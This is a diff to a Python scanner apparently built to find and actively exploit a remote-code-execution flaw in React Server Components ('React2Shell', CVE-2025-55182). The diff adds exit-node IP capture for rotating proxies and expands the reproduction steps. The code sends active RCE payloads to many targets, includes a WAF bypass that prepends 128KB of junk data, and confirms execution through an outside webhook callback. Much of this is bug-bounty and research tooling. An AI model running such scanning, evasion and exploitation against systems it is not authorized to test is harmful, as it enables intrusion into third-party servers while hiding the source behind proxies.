@@ -4,8 +4,12 @@ React2Shell (CVE-2025-55182) Multi-Target Scanner with Proxy Support
 Includes WAF detection, Flight protocol checks, Active RCE payload testing
 Supports Webshare.io proxy rotation with health checks
 
-Version: v2.23.0
+Version: v2.24.0
 Updated: December 2025
+
+v2.24.0 Changes:
+- Proxy IP tracking: Captures exit node IP used for each vulnerability detection
+- Enhanced reproduction steps: Added manual verification process for bug bounty programs
 
 v2.23.0 Changes:
 - Enhanced logging: Shows NVD API key (masked) and Callback URL at scan start
@@ -627,6 +631,25 @@ class PayloadTester:
             'vercel_bypass': True
         }
 
+    def _get_proxy_ip(self, proxies=None):
+        """Get the actual proxy IP (exit node) that was used for the request"""
+        if not proxies:
+            return None
+        try:
+            # Use the same proxy to get the exit node IP
+            response = requests.get(
+                'https://api.ipify.org?format=json',
+                proxies=proxies,
+                timeout=5,
+                verify=False
+            )
+            if response.status_code == 200:
+                return response.json().get('ip', None)
+        except Exception:
+            # If we can't get the IP, that's okay - just return None
+            pass
+        return None
+
     def check_rce_response(self, response, payload_type='math'):
         """
         Check if response indicates successful RCE.
@@ -824,6 +847,9 @@ class PayloadTester:
                         result['successful_endpoint'] = endpoint
                         result['all_attempts'].append(attempt)
 
+                        # Get proxy IP (exit node) that was used for this request
+                        proxy_ip = self._get_proxy_ip(proxies)
+
                         # Capture full request details for reproduction
                         result['request_details'] = {
                             'method': 'POST',
@@ -833,6 +859,7 @@ class PayloadTester:
                             'content_type': payload_data.get('content_type'),
                             'response_status': response.status_code,
                             'response_headers': dict(response.headers),
+                            'proxy_ip': proxy_ip,  # Capture the proxy IP used
                         }
 
                         # Generate curl command for reproduction
@@ -843,7 +870,7 @@ class PayloadTester:
                         # Generate reproduction steps
                         result['reproduction_steps'] = self._generate_reproduction_steps(
                             test_url, req_headers, payload_data, payload_name,
-                            response, rce_check, self.callback_url
+                            response, rce_check, self.callback_url, waf_bypass=False
                         )
 
                         # Track success
@@ -886,6 +913,9 @@ class PayloadTester:
                             result['successful_endpoint'] = endpoint
                             result['all_attempts'].append(attempt)
 
+                            # Get proxy IP (exit node) that was used for this request
+                            proxy_ip = self._get_proxy_ip(proxies)
+
                             # Capture full request details for reproduction (with WAF bypass)
                             result['request_details'] = {
                                 'method': 'POST',
@@ -897,6 +927,7 @@ class PayloadTester:
                                 'response_headers': dict(bypass_response.headers),
                                 'waf_bypass': True,
                                 'junk_size_bytes': bypass_payload.get('junk_size', self.waf_junk_size),
+                                'proxy_ip': proxy_ip,  # Capture the proxy IP used
                             }
 
                             # Generate curl command for reproduction
@@ -1042,49 +1073,78 @@ EXPECTED CALCULATION:
   {expected_calc}
 
 --------------------------------------------------------------------------------
-STEP 4: EXECUTE THE TEST
+STEP 4: MANUAL VERIFICATION PROCESS
+--------------------------------------------------------------------------------
+To manually confirm this vulnerability on your site, follow these steps:
+
+1. SET UP CALLBACK VERIFICATION:
+   a. Visit https://webhook.site
+   b. Copy your unique webhook URL (e.g., https://webhook.site/abc-123-def)
+   c. Replace <CALLBACK> in the payload below with your webhook URL
+
+2. PREPARE THE PAYLOAD:
+   The payload executes: 41 * 271 = 11111
+   This calculation result will appear in:
+   - X-Action-Redirect header (if present)
+   - Response body
+   - Your webhook callback URL parameter (?r=11111)
+
+3. SEND THE REQUEST:
+   Use the curl command provided below, or use any HTTP client (Burp Suite, 
+   Postman, etc.) with the same headers and body.
+
+4. VERIFY THE RESULTS:
+   a. Check response headers for: X-Action-Redirect: /login?a=11111
+   b. Check response body for the number "11111" (not from request echo)
+   c. Check your webhook.site for incoming request with ?r=11111 parameter
+
+--------------------------------------------------------------------------------
+STEP 5: CURL COMMAND FOR REPRODUCTION
 --------------------------------------------------------------------------------
 """
-
         if waf_bypass:
             steps += f"""
-NOTE: WAF bypass required - prepend 128KB of random characters to the body.
+NOTE: WAF bypass was required - the body includes 128KB of random junk data
+prepended to the payload. This bypasses WAF inspection buffers.
 
-Option A: Use the scanner tool:
-  python3 react_scanner_proxy.py -f target.txt --callback "YOUR_WEBHOOK_URL"
-
-Option B: Use the provided curl command (includes WAF bypass junk):
+{self._generate_curl_command(url, headers, payload_data['body'], waf_bypass)}
 """
         else:
-            steps += """
-Option A: Use the scanner tool:
-  python3 react_scanner_proxy.py -f target.txt --callback "YOUR_WEBHOOK_URL"
-
-Option B: Use curl directly:
+            steps += f"""
+{self._generate_curl_command(url, headers, payload_data['body'], waf_bypass)}
 """
 
         steps += f"""
-{self._generate_curl_command(url, headers, payload_data['body'], waf_bypass)}
-
 --------------------------------------------------------------------------------
-STEP 5: VERIFY EXPLOITATION
+STEP 6: VERIFY EXPLOITATION
 --------------------------------------------------------------------------------
 Verification method used: {verification_method.upper()}
 Evidence: {evidence}
 
-CHECK FOR THESE INDICATORS:
+MANUAL VERIFICATION CHECKLIST:
 
-1. X-Action-Redirect Header:
-   Look for: X-Action-Redirect: /login?a=11111
-   The "11111" is the result of 41*271, proving code execution.
+✓ 1. X-Action-Redirect Header Check:
+   - Inspect response headers
+   - Look for: X-Action-Redirect: /login?a=11111
+   - The "11111" is the result of 41*271, proving code execution
+   - If this header is present, RCE is confirmed
 
-2. Response Body:
-   Search for "11111" in the response (not echoed from request).
+✓ 2. Response Body Analysis:
+   - Search response body for the number "11111"
+   - Ensure it's not just echoed from the request
+   - The calculation result in the body proves server-side execution
 
-3. Callback Verification (MOST DEFINITIVE):
-   Check your webhook.site for incoming request:
-   - URL will contain: ?r=11111
+✓ 3. Callback Verification (MOST DEFINITIVE):
+   - Check your webhook.site dashboard
+   - Look for incoming GET request
+   - URL parameter should contain: ?r=11111
    - This proves the server executed: $((41*271)) = 11111
+   - Timestamp confirms when the code executed
+
+✓ 4. Network Logs:
+   - Check server logs for the POST request to {url}
+   - Verify the request was processed
+   - Look for any error messages or unusual activity
 
 --------------------------------------------------------------------------------
 STEP 6: DOCUMENT EVIDENCE
@@ -3765,6 +3825,9 @@ class ReactScanner:
                     print(f"  Method: {req_details.get('method', 'POST')}")
                     print(f"  Full URL: {req_details.get('url', url + endpoint)}")
                     print(f"  Content-Type: {req_details.get('content_type', 'multipart/form-data')}")
+                    proxy_ip = req_details.get('proxy_ip')
+                    if proxy_ip:
+                        print(f"  Proxy IP (Exit Node): {proxy_ip}")
                     print(f"\n  Headers Sent:")
                     for hdr, val in req_details.get('headers', {}).items():
                         print(f"    {hdr}: {val}")
@@ -4151,9 +4214,13 @@ def save_results(results, output_format='json', output_file=None):
 
 def main():
     parser = argparse.ArgumentParser(
-        description='React2Shell Scanner v2.23.0 - UPDATED December 2025',
+        description='React2Shell Scanner v2.24.0 - UPDATED December 2025',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
+UPDATES in v2.24.0:
+  - Proxy IP tracking: Captures exit node IP for each vulnerability detection
+  - Enhanced reproduction steps with manual verification process
+
 UPDATES in v2.23.0:
   - Enhanced logging: Shows NVD API key (masked) and Callback URL at scan start
   - Detailed scan activity logging: Displays when auth-bypass, payload execution, or callbacks are being used
